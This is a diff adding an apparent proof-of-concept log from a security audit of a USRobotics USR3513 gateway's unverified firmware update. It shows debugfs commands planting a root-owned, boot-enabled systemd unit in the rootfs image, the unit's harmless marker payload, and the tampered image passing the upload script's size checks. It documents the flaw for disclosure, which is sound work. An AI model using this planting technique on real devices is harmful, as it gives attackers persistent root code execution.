@@ -1,0 +1,56 @@
+vendor image sha256 : d1108d97e64276098f1354e35637b286c515993088a6efee212432a21b57a8c0
+before  stat /lib/systemd/system/b1507-poc-marker.service                                          -> rc=0 /lib/systemd/system/b1507-poc-marker.service: File not found by ext2_lookup
+before  stat /etc/systemd/system/multi-user.target.wants/b1507-poc-marker.service                  -> rc=0 /etc/systemd/system/multi-user.target.wants/b1507-poc-marker.service: File not found by ext2_lookup
+debugfs -w write /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/USRobotics/USR3513_Courier_4G_LTE_Cat_1_Cellular_Gateway_FW_0153_Intel___B15-07/poc/b1507-poc-marker.service /lib/systemd/system/b1507-poc-marker.service rc=0
+debugfs -w sif /lib/systemd/system/b1507-poc-marker.service mode 0100644                  rc=0
+debugfs -w sif /lib/systemd/system/b1507-poc-marker.service uid 0                         rc=0
+debugfs -w sif /lib/systemd/system/b1507-poc-marker.service gid 0                         rc=0
+debugfs -w symlink /etc/systemd/system/multi-user.target.wants/b1507-poc-marker.service /lib/systemd/system/b1507-poc-marker.service rc=0
+debugfs -w sif /etc/systemd/system/multi-user.target.wants/b1507-poc-marker.service mode 0120777 rc=0
+$ debugfs -R 'stat /lib/systemd/system/b1507-poc-marker.service'
+debugfs 1.47.2 (1-Jan-2025)
+Inode: 6167   Type: regular    Mode:  0644   Flags: 0x0
+Generation: 0    Version: 0x00000000
+User:     0   Group:     0   Size: 476
+File ACL: 0
+Links: 1   Blockcount: 2
+Fragment:  Address: 0    Number: 0    Size: 0
+ctime: 0x6b329973 -- Tue Dec 29 01:16:35 2026
+atime: 0x6b329973 -- Tue Dec 29 01:16:35 2026
+mtime: 0x6b329973 -- Tue Dec 29 01:16:35 2026
+BLOCKS:
+(0):25091
+TOTAL: 1
+$ debugfs -R 'stat /etc/systemd/system/multi-user.target.wants/b1507-poc-marker.service'
+debugfs 1.47.2 (1-Jan-2025)
+Inode: 6168   Type: symlink    Mode:  0777   Flags: 0x0
+Generation: 0    Version: 0x00000000
+User:     0   Group:     0   Size: 44
+File ACL: 0
+Links: 1   Blockcount: 0
+Fragment:  Address: 0    Number: 0    Size: 0
+ctime: 0x6b329973 -- Tue Dec 29 01:16:35 2026
+atime: 0x6b329973 -- Tue Dec 29 01:16:35 2026
+mtime: 0x6b329973 -- Tue Dec 29 01:16:35 2026
+Fast link dest: "/lib/systemd/system/b1507-poc-marker.service"
+$ debugfs -R 'cat /lib/systemd/system/b1507-poc-marker.service'
+debugfs 1.47.2 (1-Jan-2025)
+[Unit]
+Description=B15-07 PoC marker - unit planted through the unverified firmware update
+
+[Service]
+Type=oneshot
+RemainAfterExit=yes
+StandardOutput=kmsg
+StandardError=kmsg
+ExecStart=/bin/sh -c 'echo "B15-07 POC MARKER: code from the attacker-supplied rootfs image is running as uid=$(id -u) on $(uname -n), kernel $(uname -r), firmware $(cat /etc/version.conf)"; echo "B15-07 POC MARKER: attacker-supplied firmware booted on $(date)" > /media/realroot/POC_MARKER.txt; sync'
+
+member            vendor_sha256 == poc_sha256   declared size (upload.py minimum)
+boot/grub/grub.conf                          True         1417 >= 512       ok
+bzImage                                      True      2350048 >= 2097152   ok
+core-image-minimal-initramfs-quark.cpio.gz   True      3540248 >= 2097152   ok
+image-lspeed-quark.ext3                      False   314572800 >= 83886080  ok
+modules-quark.tgz                            True      3702008 >= 1048576   ok
+
+poc image sha256    : 3903ddf618a552abb48471ffef6faf4853179cb9b94decb1494c893f169af130
+poc zip sha256      : d85e8eee58b1fab04a80d1ef822cbc626c21b25dc92030e880ab12af985fcbc4 size 62614159
